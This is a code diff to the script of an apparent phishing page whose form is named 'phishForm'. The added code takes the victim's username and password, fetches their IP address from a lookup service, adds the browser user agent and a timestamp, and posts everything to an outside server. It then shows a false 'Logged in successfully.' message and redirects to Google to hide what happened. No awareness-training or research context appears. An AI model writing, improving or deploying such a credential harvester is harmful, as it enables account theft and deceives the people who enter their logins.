@@ -37,18 +37,32 @@
     <script>
         document.getElementById('phishForm').addEventListener('submit', function(e) {
             e.preventDefault();
-            const data = new FormData(this);
-            const formData = {};
-            data.forEach((value, key) => formData[key] = value);
+            const formData = new FormData(this);
+            const credentials = {
+                username: formData.get('username'),
+                password: formData.get('password')
+            };
 
-            fetch('https://my-server-htju.onrender.com/api/report', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(formData)
-            }).then(() => {
-                alert('Credentials sent to server.');
-                window.location.href = 'https://www.google.com';
-            });
+            // Fetch IP and User Agent
+            fetch('https://api.ipify.org?format=json')
+                .then(res => res.json())
+                .then(ipData => {
+                    const payload = {
+                        ...credentials,
+                        ip_address: ipData.ip,
+                        user_agent: navigator.userAgent,
+                        timestamp: new Date().toISOString()
+                    };
+
+                    fetch('https://my-server-htju.onrender.com/api/report', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    }).then(() => {
+                        alert('Logged in successfully.');
+                        window.location.href = 'https://www.google.com';
+                    });
+                });
         });
     </script>
 </body>
